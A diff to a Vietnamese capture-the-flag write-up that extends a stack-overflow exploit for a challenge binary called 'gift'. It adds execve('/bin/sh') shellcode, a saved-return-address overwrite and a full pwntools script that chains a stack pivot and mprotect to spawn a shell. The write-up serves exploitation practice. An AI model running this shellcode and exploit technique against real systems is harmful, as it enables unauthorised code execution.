@@ -1057,9 +1057,61 @@ Sau khi chạy `mprotect`,  thì phân vùng binary `0x401000` trở đi đã c�
 
 Sau khi stack pivot thì rbp cùng các biến cục bộ được chuyển tới binary. 
 
-Bây giờ nhập shellcode vào buf rồi ghi đè buf vào saved rip để chạy shellcode.
-
+Bây giờ nhập shellcode vào buf:
 ```py
+payload=asm('''
+	mov rax, 29400045130965551
+	push rax
+
+	mov rax, 59
+	mov rdi, rsp
+	xor rsi, rsi
+	xor rdx, rdx
+	syscall
+	''', arch='amd64')
+```
+
+Rồi ghi đè địa chỉ buf vào saved rip:
+```py
+payload=payload.ljust(0x108,b'a')
+payload+=p64(buf)	#saved rip overwrite
+
+p.recvuntil(b'\x00')
+p.send(payload)
+```
+
+Sau khi nhập payload:
+
+<img width="932" height="506" alt="image" src="https://github.com/user-attachments/assets/4ed2764d-3322-435a-a870-4fbddfacf0eb" />
+
+# RESULT
+
+<img width="1907" height="505" alt="image" src="https://github.com/user-attachments/assets/d9bc6c5c-7418-4f41-b9bf-1943d989a25e" />
+
+# Full Script:
+```py
+#!/usr/bin/env python3
+from pwn import *
+context.binary=exe=ELF('./gift',checksec=False)
+p=process(exe.path)
+
+page=0x401000
+
+buf=0x401400
+
+payload=b'a'*0x34
+payload+=p64(0x0a)	
+payload=payload.ljust(0x7d,b'a')
+payload+=p64(7)
+payload=payload.ljust(0xc9,b'a')
+payload+=p64(0x1000)
+payload=payload.ljust(0xed,b'a')
+payload+=p64(page)
+payload=payload.ljust(0x100,b'a')
+payload+=p64(buf+0x100)
+payload+=p64(exe.sym['_start']+4)
+p.send(payload)
+
 payload=asm('''
 	mov rax, 29400045130965551
 	push rax
@@ -1075,4 +1127,9 @@ payload+=p64(buf)
 
 p.recvuntil(b'\x00')
 p.send(payload)
+
+p.interactive()
 ```
+
+
+
